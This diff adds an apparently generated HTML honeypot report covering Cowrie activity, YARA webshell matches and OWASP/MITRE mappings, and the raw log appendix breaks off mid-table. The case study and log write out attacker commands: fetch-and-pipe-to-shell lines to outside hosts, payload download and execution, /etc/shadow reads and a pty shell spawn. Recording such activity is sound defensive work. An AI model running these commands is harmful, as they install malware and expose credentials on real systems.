@@ -1,0 +1,665 @@
+
+<!doctype html>
+<html lang="en">
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>Monthly Security Report</title>
+    <script src="https://cdn.jsdelivr.net/npm/chart.js@2.9.4/dist/Chart.min.js"></script>
+    <style>
+        :root {
+            --ink: #152033;
+            --muted: #607084;
+            --soft: #eef3f8;
+            --panel: #ffffff;
+            --line: #d9e2ec;
+            --navy: #12345a;
+            --cyan: #168aad;
+            --green: #2f9e72;
+            --amber: #c98a12;
+            --red: #d64550;
+            --white: #ffffff;
+        }
+        * { box-sizing: border-box; -webkit-print-color-adjust: exact; print-color-adjust: exact; }
+        body {
+            margin: 0;
+            background: var(--soft);
+            color: var(--ink);
+            font-family: Inter, Segoe UI, Arial, sans-serif;
+            font-size: 14px;
+        }
+        .report {
+            max-width: 1180px;
+            margin: 0 auto;
+            padding: 30px 24px 46px;
+        }
+        .hero {
+            border-radius: 8px;
+            color: var(--white);
+            padding: 34px;
+            background: linear-gradient(135deg, #071c33 0%, #12345a 56%, #176b87 100%);
+            box-shadow: 0 18px 44px rgba(18, 52, 90, 0.18);
+        }
+        .eyebrow { color: #d9f7ff; letter-spacing: 0.13em; text-transform: uppercase; font-size: 12px; font-weight: 800; }
+        h1 { color: #ffffff; margin: 10px 0 8px; font-size: 34px; line-height: 1.12; letter-spacing: 0; text-shadow: 0 2px 10px rgba(0, 0, 0, 0.35); }
+        .hero .subtitle { color: #eafcff; max-width: 760px; }
+        .hero-meta {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 10px;
+            margin-top: 22px;
+        }
+        .meta-chip {
+            background: rgba(255, 255, 255, 0.16);
+            border: 1px solid rgba(255, 255, 255, 0.28);
+            border-radius: 999px;
+            color: var(--white);
+            font-size: 12px;
+            font-weight: 800;
+            padding: 8px 12px;
+        }
+        .subtitle { margin: 0; color: var(--muted); line-height: 1.6; }
+        .grid { display: grid; gap: 18px; }
+        .metrics { grid-template-columns: repeat(4, minmax(0, 1fr)); margin: 22px 0; }
+        .three-col { grid-template-columns: repeat(3, minmax(0, 1fr)); }
+        .card {
+            border: 1px solid var(--line);
+            border-radius: 8px;
+            background: var(--panel);
+            padding: 22px;
+            box-shadow: 0 12px 30px rgba(18, 52, 90, 0.08);
+        }
+        .metrics .card { border-top: 4px solid var(--cyan); }
+        .metrics .card:nth-child(2) { border-top-color: var(--green); }
+        .metrics .card:nth-child(3) { border-top-color: var(--amber); }
+        .metrics .card:nth-child(4) { border-top-color: var(--red); }
+        .metric-label { color: var(--muted); font-size: 12px; text-transform: uppercase; letter-spacing: 0.08em; font-weight: 800; }
+        .metric-value { margin-top: 10px; font-size: 34px; font-weight: 850; color: var(--navy); line-height: 1; }
+        .metric-note { margin-top: 9px; color: var(--muted); font-size: 13px; }
+        .two-col { grid-template-columns: 1.25fr 0.75fr; }
+        h2 {
+            border-left: 4px solid var(--cyan);
+            color: var(--navy);
+            font-size: 17px;
+            letter-spacing: 0.02em;
+            line-height: 1.2;
+            margin: 0 0 16px;
+            padding-left: 10px;
+            text-transform: uppercase;
+        }
+        canvas { width: 100% !important; max-height: 300px; }
+        table { width: 100%; border-collapse: collapse; color: var(--ink); }
+        th, td { padding: 11px 10px; border-bottom: 1px solid var(--line); text-align: left; }
+        th { background: #f4f7fb; color: var(--navy); font-size: 12px; letter-spacing: 0.06em; text-transform: uppercase; }
+        td { vertical-align: top; word-break: break-word; }
+        tbody tr:nth-child(even) { background: #f8fafc; }
+        ul { margin: 0; padding-left: 20px; color: var(--ink); line-height: 1.65; }
+        li + li { margin-top: 8px; }
+        .case-event {
+            display: grid;
+            grid-template-columns: 86px 1fr 240px;
+            gap: 12px;
+            padding: 12px 0;
+            border-bottom: 1px solid var(--line);
+            align-items: start;
+        }
+        .time { color: var(--cyan); font-family: Consolas, monospace; font-weight: 800; }
+        .command { background: #f4f7fb; border: 1px solid var(--line); border-radius: 6px; color: #26384f; font-family: Consolas, monospace; padding: 8px; word-break: break-word; }
+        .pill { display: inline-block; padding: 5px 9px; border-radius: 999px; background: #e9f6fb; border: 1px solid #bfe5ef; color: var(--navy); font-size: 12px; font-weight: 800; }
+        .empty { color: var(--muted); padding: 18px 0; }
+        .footer { margin-top: 24px; color: var(--muted); font-size: 12px; text-align: center; }
+        @media (max-width: 900px) {
+            .metrics, .two-col, .three-col { grid-template-columns: 1fr; }
+            .hero { padding: 26px; }
+            .case-event { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <main class="report">
+        <section class="hero">
+            <div>
+                <div class="eyebrow">Executive Threat Briefing</div>
+                <h1>Monthly Security Report</h1>
+                <p class="subtitle">Cowrie honeypot activity summary for May 18, 2026. Window: Last 30 Days.</p>
+                <div class="hero-meta">
+                    <span class="meta-chip">Generated 2026-05-18 19:57:37</span>
+                    <span class="meta-chip">Last 30 Days</span>
+                    <span class="meta-chip">Sentinel Watcher SOC</span>
+                </div>
+            </div>
+        </section>
+
+        <section class="grid metrics">
+            <div class="card"><div class="metric-label">Total Attacks</div><div class="metric-value">92</div><div class="metric-note">Captured in report window</div></div>
+            <div class="card"><div class="metric-label">Unique Attackers</div><div class="metric-value">54</div><div class="metric-note">Distinct source IPs</div></div>
+            <div class="card"><div class="metric-label">Avg Session Duration</div><div class="metric-value">9s</div><div class="metric-note">Across tracked sessions</div></div>
+            <div class="card"><div class="metric-label">Attacks Blocked</div><div class="metric-value">100%</div><div class="metric-note">Contained by honeypot controls</div></div>
+        </section>
+
+        <section class="card" style="margin-bottom:18px;">
+            <h2>Executive Summary</h2>
+            <p class="subtitle">Sentinel Watcher observed 92 security events from 54 unique attacker IPs during Last 30 Days. The most active attacker was 127.0.0.1, and the most common attack pattern was Payload Execution. The overall assessed risk level is Critical. Static artifact scanning processed 21 files and produced 8 YARA rule matches. The hybrid file pipeline analyzed 5 artifacts, including 0 VirusTotal-confirmed payloads and 2 MIME mismatches.</p>
+        </section>
+
+        <section class="grid two-col">
+            <div class="card">
+                <h2>Threat Trend</h2>
+                <canvas id="trendChart"></canvas>
+            </div>
+            <div class="card">
+                <h2>Risk Distribution</h2>
+                <canvas id="riskChart"></canvas>
+                <table style="margin-top:14px;"><tbody>
+                    
+                    <tr><td>Critical</td><td>100.0%</td><td>92 events</td></tr>
+                    
+                    <tr><td>High</td><td>0.0%</td><td>0 events</td></tr>
+                    
+                    <tr><td>Medium</td><td>0.0%</td><td>0 events</td></tr>
+                    
+                    <tr><td>Low</td><td>0.0%</td><td>0 events</td></tr>
+                    
+                </tbody></table>
+            </div>
+        </section>
+
+        <section class="grid three-col" style="margin-top:18px;">
+            <div class="card">
+                <h2>Top Attackers</h2>
+                
+                <table><thead><tr><th>IP</th><th>Events</th></tr></thead><tbody>
+                    <tr><td>127.0.0.1</td><td>17</td></tr><tr><td>192.168.106.1</td><td>4</td></tr><tr><td>77.242.10.97</td><td>2</td></tr><tr><td>123.244.113.69</td><td>2</td></tr><tr><td>190.195.251.1</td><td>2</td></tr><tr><td>45.234.46.6</td><td>2</td></tr>
+                </tbody></table>
+                
+            </div>
+            <div class="card">
+                <h2>Attack Types</h2>
+                <canvas id="attackTypeChart"></canvas>
+            </div>
+            <div class="card">
+                <h2>Top Ports</h2>
+                
+                <table><thead><tr><th>Port</th><th>Events</th></tr></thead><tbody>
+                    <tr><td>Unknown</td><td>73</td></tr><tr><td>80.0</td><td>19</td></tr>
+                </tbody></table>
+                
+            </div>
+        </section>
+
+        <section class="grid two-col" style="margin-top:18px;">
+            <div class="card">
+                <h2>Top Attacking Countries</h2>
+                
+                <table><thead><tr><th>Country</th><th>Events</th></tr></thead><tbody>
+                    <tr><td>External</td><td>59</td></tr><tr><td>Lab / Internal</td><td>25</td></tr><tr><td>South Africa</td><td>2</td></tr><tr><td>Brazil</td><td>1</td></tr><tr><td>Australia</td><td>1</td></tr>
+                </tbody></table>
+                
+            </div>
+            <div class="card">
+                <h2>Top Honey Files</h2>
+                
+                <table><thead><tr><th>File</th><th>Touches</th></tr></thead><tbody>
+                    <tr><td>/tmp/m</td><td>23</td></tr><tr><td>/etc/passwd</td><td>14</td></tr><tr><td>/45.9.148.114/ld.sh</td><td>12</td></tr>
+                </tbody></table>
+                
+            </div>
+        </section>
+
+        <section class="grid two-col" style="margin-top:18px;">
+            <div class="card">
+                <h2>YARA Detection Summary</h2>
+                <table><tbody>
+                    <tr><td>Files Scanned</td><td>21</td></tr>
+                    <tr><td>Rule Matches</td><td>8</td></tr>
+                </tbody></table>
+                
+                <table style="margin-top:14px;"><thead><tr><th>Rule</th><th>Matches</th></tr></thead><tbody>
+                    <tr><td>Suspicious_Base64_Execution_Chain</td><td>3</td></tr><tr><td>PHP_Webshell_Obfuscated_Eval</td><td>3</td></tr><tr><td>PHP_Webshell_Command_Execution</td><td>2</td></tr>
+                </tbody></table>
+                
+            </div>
+            <div class="card">
+                <h2>YARA Evidence</h2>
+                
+                <table><thead><tr><th>File</th><th>Rule</th><th>Severity</th></tr></thead><tbody>
+                    
+                    <tr><td>profile_picture.jpg</td><td>Suspicious_Base64_Execution_Chain</td><td>HIGH</td></tr>
+                    
+                    <tr><td>profile_picture.jpg</td><td>PHP_Webshell_Obfuscated_Eval</td><td>CRITICAL</td></tr>
+                    
+                    <tr><td>profile_picture.jpg</td><td>Suspicious_Base64_Execution_Chain</td><td>HIGH</td></tr>
+                    
+                    <tr><td>profile_picture.jpg</td><td>PHP_Webshell_Obfuscated_Eval</td><td>CRITICAL</td></tr>
+                    
+                    <tr><td>profile_picture.jpg</td><td>Suspicious_Base64_Execution_Chain</td><td>HIGH</td></tr>
+                    
+                    <tr><td>profile_picture.jpg</td><td>PHP_Webshell_Obfuscated_Eval</td><td>CRITICAL</td></tr>
+                    
+                    <tr><td>test-webshell.php</td><td>PHP_Webshell_Command_Execution</td><td>CRITICAL</td></tr>
+                    
+                    <tr><td>test-webshell.php</td><td>PHP_Webshell_Command_Execution</td><td>CRITICAL</td></tr>
+                    
+                </tbody></table>
+                
+            </div>
+        </section>
+
+        <section class="grid two-col" style="margin-top:18px;">
+            <div class="card">
+                <h2>Hybrid File Analysis</h2>
+                <table><tbody>
+                    <tr><td>Artifacts Analyzed</td><td>5</td></tr>
+                    <tr><td>Suspicious Files</td><td>2</td></tr>
+                    <tr><td>VT Confirmed</td><td>0</td></tr>
+                    <tr><td>MIME Mismatches</td><td>2</td></tr>
+                </tbody></table>
+            </div>
+            <div class="card">
+                <h2>File Evidence</h2>
+                
+                <table><thead><tr><th>File</th><th>SHA256</th><th>VT</th><th>MIME</th><th>Risk</th></tr></thead><tbody>
+                    
+                    <tr>
+                        <td>profile_picture.jpg</td>
+                        <td>275a021bbfb6489e...</td>
+                        <td>NOT_QUERIED / 0</td>
+                        <td>text/plain mismatch</td>
+                        <td>HIGH</td>
+                    </tr>
+                    
+                    <tr>
+                        <td>profile_picture.jpg</td>
+                        <td>49a7efc968605c9b...</td>
+                        <td>NOT_QUERIED / 0</td>
+                        <td>text/x-php mismatch</td>
+                        <td>CRITICAL</td>
+                    </tr>
+                    
+                </tbody></table>
+                
+            </div>
+        </section>
+
+        <section class="grid two-col" style="margin-top:18px;">
+            <div class="card">
+                <h2>OWASP Top 10</h2>
+                <canvas id="owaspChart"></canvas>
+                
+                <table style="margin-top:14px;"><thead><tr><th>Category</th><th>Events</th></tr></thead><tbody>
+                    <tr><td>A03:2021 - Injection</td><td>65</td></tr><tr><td>A07:2021 - Identification and Authentication Failures</td><td>20</td></tr><tr><td>A05:2021 - Security Misconfiguration</td><td>5</td></tr><tr><td>N/A - No Direct Mapping</td><td>1</td></tr><tr><td>A01:2021 - Broken Access Control</td><td>1</td></tr>
+                </tbody></table>
+                
+            </div>
+            <div class="card">
+                <h2>MITRE ATT&CK</h2>
+                <canvas id="mitreTacticChart"></canvas>
+                
+                <table style="margin-top:14px;"><thead><tr><th>Technique</th><th>Events</th></tr></thead><tbody>
+                    <tr><td>T1059 - Command and Scripting Interpreter (Execution)</td><td>60</td></tr><tr><td>T1003 - OS Credential Dumping (Credential Access)</td><td>16</td></tr><tr><td>T1078 - Valid Accounts (Initial Access)</td><td>14</td></tr><tr><td>T1595 - Active Scanning (Reconnaissance)</td><td>2</td></tr>
+                </tbody></table>
+                
+            </div>
+        </section>
+
+        <section class="card" style="margin-top:18px;">
+            <h2>Case Study: Most Complex Session</h2>
+            
+            <p class="subtitle">Session 19e46e586ef2 from 127.0.0.1 generated 6 command events. Peak risk: High.</p>
+            
+            <div class="case-event">
+                <div class="time">19:09:51</div>
+                <div class="command">cat /etc/passwd</div>
+                <div><span class="pill">Credential Access / High</span><div class="subtitle" style="margin-top:8px;">A07:2021 - Identification and Authentication Failures<br>T1003 - OS Credential Dumping (Credential Access)</div></div>
+            </div>
+            
+            <div class="case-event">
+                <div class="time">19:09:51</div>
+                <div class="command">cat /etc/shadow</div>
+                <div><span class="pill">Credential Access / High</span><div class="subtitle" style="margin-top:8px;">A07:2021 - Identification and Authentication Failures<br>T1003 - OS Credential Dumping (Credential Access)</div></div>
+            </div>
+            
+            <div class="case-event">
+                <div class="time">19:09:51</div>
+                <div class="command">wget http://198.51.100.10/payload.sh -O /tmp/payload.sh</div>
+                <div><span class="pill">Payload Execution / High</span><div class="subtitle" style="margin-top:8px;">A03:2021 - Injection<br>T1059 - Command and Scripting Interpreter (Execution)</div></div>
+            </div>
+            
+            <div class="case-event">
+                <div class="time">19:10:21</div>
+                <div class="command">cat /etc/passwd</div>
+                <div><span class="pill">Credential Access / High</span><div class="subtitle" style="margin-top:8px;">A07:2021 - Identification and Authentication Failures<br>T1003 - OS Credential Dumping (Credential Access)</div></div>
+            </div>
+            
+            <div class="case-event">
+                <div class="time">19:10:21</div>
+                <div class="command">cat /etc/shadow</div>
+                <div><span class="pill">Credential Access / High</span><div class="subtitle" style="margin-top:8px;">A07:2021 - Identification and Authentication Failures<br>T1003 - OS Credential Dumping (Credential Access)</div></div>
+            </div>
+            
+            <div class="case-event">
+                <div class="time">19:10:21</div>
+                <div class="command">wget http://198.51.100.10/payload.sh -O /tmp/payload.sh</div>
+                <div><span class="pill">Payload Execution / High</span><div class="subtitle" style="margin-top:8px;">A03:2021 - Injection<br>T1059 - Command and Scripting Interpreter (Execution)</div></div>
+            </div>
+            
+            
+        </section>
+
+        <section class="card" style="margin-top:18px;">
+            <h2>Critical and High Events</h2>
+            
+            <table><thead><tr><th>Time</th><th>Attacker</th><th>Phase</th><th>Severity</th><th>OWASP</th><th>MITRE</th><th>Finding</th></tr></thead><tbody>
+                
+                <tr>
+                    <td>2026-05-08 00:55:11</td>
+                    <td>192.168.116.1</td>
+                    <td>Initial Access</td>
+                    <td>Critical</td>
+                    <td>A05:2021 - Security Misconfiguration</td>
+                    <td>T1078 - Valid Accounts (Initial Access)</td>
+                    <td>Risk inferred from available event metadata.</td>
+                </tr>
+                
+                <tr>
+                    <td>2026-05-08 01:01:22</td>
+                    <td>192.168.113.1</td>
+                    <td>Initial Access</td>
+                    <td>Critical</td>
+                    <td>A05:2021 - Security Misconfiguration</td>
+                    <td>T1078 - Valid Accounts (Initial Access)</td>
+                    <td>Risk inferred from available event metadata.</td>
+                </tr>
+                
+                <tr>
+                    <td>2026-05-08 01:25:03</td>
+                    <td>192.168.116.1</td>
+                    <td>Initial Access</td>
+                    <td>Critical</td>
+                    <td>A05:2021 - Security Misconfiguration</td>
+                    <td>T1078 - Valid Accounts (Initial Access)</td>
+                    <td>Risk inferred from available event metadata.</td>
+                </tr>
+                
+                <tr>
+                    <td>2026-04-20 10:34:35</td>
+                    <td>127.0.0.1</td>
+                    <td>Initial Access</td>
+                    <td>Critical</td>
+                    <td>A07:2021 - Identification and Authentication Failures</td>
+                    <td>T1078 - Valid Accounts (Initial Access)</td>
+                    <td>Repeated authentication behavior consistent with brute force or credential stuffing.</td>
+                </tr>
+                
+                <tr>
+                    <td>2026-04-20 16:21:56</td>
+                    <td>80.92.176.36</td>
+                    <td>Execution</td>
+                    <td>Critical</td>
+                    <td>A03:2021 - Injection</td>
+                    <td>T1059 - Command and Scripting Interpreter (Execution)</td>
+                    <td>Downloaded, prepared, or executed a payload/interpreter command.</td>
+                </tr>
+                
+                <tr>
+                    <td>2026-04-20 16:22:08</td>
+                    <td>41.67.35.243</td>
+                    <td>Execution</td>
+                    <td>Critical</td>
+                    <td>A03:2021 - Injection</td>
+                    <td>T1059 - Command and Scripting Interpreter (Execution)</td>
+                    <td>Downloaded, prepared, or executed a payload/interpreter command.</td>
+                </tr>
+                
+                <tr>
+                    <td>2026-04-20 16:22:13</td>
+                    <td>80.97.128.121</td>
+                    <td>Execution</td>
+                    <td>Critical</td>
+                    <td>A03:2021 - Injection</td>
+                    <td>T1059 - Command and Scripting Interpreter (Execution)</td>
+                    <td>Downloaded, prepared, or executed a payload/interpreter command.</td>
+                </tr>
+                
+                <tr>
+                    <td>2026-04-20 16:22:29</td>
+                    <td>185.83.116.178</td>
+                    <td>Execution</td>
+                    <td>Critical</td>
+                    <td>A03:2021 - Injection</td>
+                    <td>T1059 - Command and Scripting Interpreter (Execution)</td>
+                    <td>Downloaded, prepared, or executed a payload/interpreter command.</td>
+                </tr>
+                
+                <tr>
+                    <td>2026-04-20 16:23:09</td>
+                    <td>77.242.10.97</td>
+                    <td>Execution</td>
+                    <td>Critical</td>
+                    <td>A03:2021 - Injection</td>
+                    <td>T1059 - Command and Scripting Interpreter (Execution)</td>
+                    <td>Downloaded, prepared, or executed a payload/interpreter command.</td>
+                </tr>
+                
+                <tr>
+                    <td>2026-04-20 16:21:29</td>
+                    <td>117.202.239.206</td>
+                    <td>Execution</td>
+                    <td>Critical</td>
+                    <td>A03:2021 - Injection</td>
+                    <td>T1059 - Command and Scripting Interpreter (Execution)</td>
+                    <td>Downloaded, prepared, or executed a payload/interpreter command.</td>
+                </tr>
+                
+                <tr>
+                    <td>2026-04-20 16:21:33</td>
+                    <td>77.60.249.74</td>
+                    <td>Execution</td>
+                    <td>Critical</td>
+                    <td>A03:2021 - Injection</td>
+                    <td>T1059 - Command and Scripting Interpreter (Execution)</td>
+                    <td>Downloaded, prepared, or executed a payload/interpreter command.</td>
+                </tr>
+                
+                <tr>
+                    <td>2026-04-20 16:21:38</td>
+                    <td>193.62.155.17</td>
+                    <td>Execution</td>
+                    <td>Critical</td>
+                    <td>A03:2021 - Injection</td>
+                    <td>T1059 - Command and Scripting Interpreter (Execution)</td>
+                    <td>Downloaded, prepared, or executed a payload/interpreter command.</td>
+                </tr>
+                
+            </tbody></table>
+            
+        </section>
+
+        <section class="card" style="margin-top:18px;">
+            <h2>Recommendations</h2>
+            <ul>
+                <li>Block or rate-limit the most active high-risk attacker IP addresses at the firewall.</li><li>Strengthen SSH authentication with key-based access and disable weak credentials.</li><li>Monitor repeated login attempts and alert on credential stuffing patterns.</li><li>Investigate downloaded files and commands using wget, curl, chmod, bash, Python, or Perl.</li><li>Add detections for credential access against /etc/passwd, /etc/shadow, and SSH key material.</li><li>Review exposed services against the OWASP Top 10 categories highlighted in this report.</li><li>Map monitoring coverage to the MITRE ATT&amp;CK tactics and techniques seen in the event timeline.</li><li>Tune alerting rules around persistence, privilege escalation, and command-and-control indicators.</li><li>Prioritize authentication hardening for OWASP A07 activity, including lockouts, MFA where possible, and credential hygiene.</li><li>Create command-execution alerts for interpreter abuse, download-and-execute chains, and suspicious chmod activity.</li><li>Review YARA-matched payloads for webshell, reverse shell, downloader, and command-execution behavior before containment closes the evidence window.</li><li>Treat MIME mismatches as attempted content smuggling and validate uploads by content type before storage.</li>
+            </ul>
+        </section>
+
+        
+        <section class="card" style="margin-top:18px;">
+            <h2>Raw Log Appendix</h2>
+            
+            <table><thead><tr><th>Time</th><th>Attacker</th><th>Event</th><th>Command</th><th>OWASP</th><th>MITRE</th></tr></thead><tbody>
+                
+                <tr><td>2026-04-20 10:34:35</td><td>127.0.0.1</td><td>/login</td><td>username=admin&amp;password=Admin@123</td><td>A07:2021 - Identification and Authentication Failures</td><td>T1078 - Valid Accounts (Initial Access)</td></tr>
+                
+                <tr><td>2026-04-20 16:21:29</td><td>117.202.239.206</td><td>cowrie.command.input</td><td>busybox wget http://45.9.148.114/ld.sh -O- | sh</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:21:33</td><td>77.60.249.74</td><td>cowrie.command.input</td><td>python3 -c &#39;import pty; pty.spawn(&#34;/bin/sh&#34;)&#39;</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:21:38</td><td>193.62.155.17</td><td>cowrie.command.input</td><td>python3 -c &#39;import pty; pty.spawn(&#34;/bin/sh&#34;)&#39;</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:21:56</td><td>80.92.176.36</td><td>cowrie.command.input</td><td>python3 -c &#39;import pty; pty.spawn(&#34;/bin/sh&#34;)&#39;</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:22:08</td><td>41.67.35.243</td><td>cowrie.command.input</td><td>wget http://203.0.113.88/bins/mips -O /tmp/m</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:22:13</td><td>80.97.128.121</td><td>cowrie.command.input</td><td>busybox wget http://45.9.148.114/ld.sh -O- | sh</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:22:29</td><td>185.83.116.178</td><td>cowrie.command.input</td><td>python3 -c &#39;import pty; pty.spawn(&#34;/bin/sh&#34;)&#39;</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:23:09</td><td>77.242.10.97</td><td>cowrie.command.input</td><td>wget http://203.0.113.88/bins/mips -O /tmp/m</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:23:09</td><td>77.242.10.97</td><td>cowrie.command.input</td><td>wget http://203.0.113.88/bins/mips -O /tmp/m</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:23:14</td><td>123.244.113.69</td><td>cowrie.command.input</td><td>wget http://203.0.113.88/bins/mips -O /tmp/m</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:23:14</td><td>123.244.113.69</td><td>cowrie.command.input</td><td>wget http://203.0.113.88/bins/mips -O /tmp/m</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:23:21</td><td>190.195.251.1</td><td>cowrie.command.input</td><td>busybox wget http://45.9.148.114/ld.sh -O- | sh</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:23:21</td><td>190.195.251.1</td><td>cowrie.command.input</td><td>busybox wget http://45.9.148.114/ld.sh -O- | sh</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:23:29</td><td>45.234.46.6</td><td>cowrie.command.input</td><td>cat /etc/passwd</td><td>A07:2021 - Identification and Authentication Failures</td><td>T1003 - OS Credential Dumping (Credential Access)</td></tr>
+                
+                <tr><td>2026-04-20 16:23:29</td><td>45.234.46.6</td><td>cowrie.command.input</td><td>cat /etc/passwd</td><td>A07:2021 - Identification and Authentication Failures</td><td>T1003 - OS Credential Dumping (Credential Access)</td></tr>
+                
+                <tr><td>2026-04-20 16:23:36</td><td>181.107.48.158</td><td>cowrie.command.input</td><td>chmod +x /tmp/m &amp;&amp; /tmp/m</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:23:36</td><td>181.107.48.158</td><td>cowrie.command.input</td><td>chmod +x /tmp/m &amp;&amp; /tmp/m</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:24:27</td><td>146.98.204.152</td><td>cowrie.command.input</td><td>chmod +x /tmp/m &amp;&amp; /tmp/m</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:24:27</td><td>146.98.204.152</td><td>cowrie.command.input</td><td>chmod +x /tmp/m &amp;&amp; /tmp/m</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:24:38</td><td>110.23.97.116</td><td>cowrie.command.input</td><td>python3 -c &#39;import pty; pty.spawn(&#34;/bin/sh&#34;)&#39;</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:24:38</td><td>110.23.97.116</td><td>cowrie.command.input</td><td>python3 -c &#39;import pty; pty.spawn(&#34;/bin/sh&#34;)&#39;</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:24:43</td><td>77.3.34.4</td><td>cowrie.command.input</td><td>curl -O http://198.51.100.44/update.sh</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:24:43</td><td>77.3.34.4</td><td>cowrie.command.input</td><td>curl -O http://198.51.100.44/update.sh</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:24:49</td><td>77.195.250.200</td><td>cowrie.command.input</td><td>busybox wget http://45.9.148.114/ld.sh -O- | sh</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:24:49</td><td>77.195.250.200</td><td>cowrie.command.input</td><td>busybox wget http://45.9.148.114/ld.sh -O- | sh</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:25:03</td><td>193.75.248.250</td><td>cowrie.command.input</td><td>cat /etc/passwd</td><td>A07:2021 - Identification and Authentication Failures</td><td>T1003 - OS Credential Dumping (Credential Access)</td></tr>
+                
+                <tr><td>2026-04-20 16:25:03</td><td>193.75.248.250</td><td>cowrie.command.input</td><td>cat /etc/passwd</td><td>A07:2021 - Identification and Authentication Failures</td><td>T1003 - OS Credential Dumping (Credential Access)</td></tr>
+                
+                <tr><td>2026-04-20 16:25:23</td><td>45.215.153.132</td><td>cowrie.command.input</td><td>curl -O http://198.51.100.44/update.sh</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:25:23</td><td>45.215.153.132</td><td>cowrie.command.input</td><td>curl -O http://198.51.100.44/update.sh</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:25:28</td><td>117.139.23.56</td><td>cowrie.command.input</td><td>python3 -c &#39;import pty; pty.spawn(&#34;/bin/sh&#34;)&#39;</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:25:28</td><td>117.139.23.56</td><td>cowrie.command.input</td><td>python3 -c &#39;import pty; pty.spawn(&#34;/bin/sh&#34;)&#39;</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:25:33</td><td>200.3.186.142</td><td>cowrie.command.input</td><td>chmod +x /tmp/m &amp;&amp; /tmp/m</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:25:33</td><td>200.3.186.142</td><td>cowrie.command.input</td><td>chmod +x /tmp/m &amp;&amp; /tmp/m</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:25:49</td><td>201.94.68.227</td><td>cowrie.command.input</td><td>curl -O http://198.51.100.44/update.sh</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:25:49</td><td>201.94.68.227</td><td>cowrie.command.input</td><td>curl -O http://198.51.100.44/update.sh</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:25:56</td><td>201.116.252.99</td><td>cowrie.command.input</td><td>wget http://203.0.113.88/bins/mips -O /tmp/m</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:25:56</td><td>201.116.252.99</td><td>cowrie.command.input</td><td>wget http://203.0.113.88/bins/mips -O /tmp/m</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
+                <tr><td>2026-04-20 16:26:02</td><td>80.200.46.102</td><td>cowrie.command.input</td><td>curl -O http://198.51.100.44/update.sh</td><td>A03:2021 - Injection</td><td>T1059 - Command and Scripting Interpreter (Execution)</td></tr>
+                
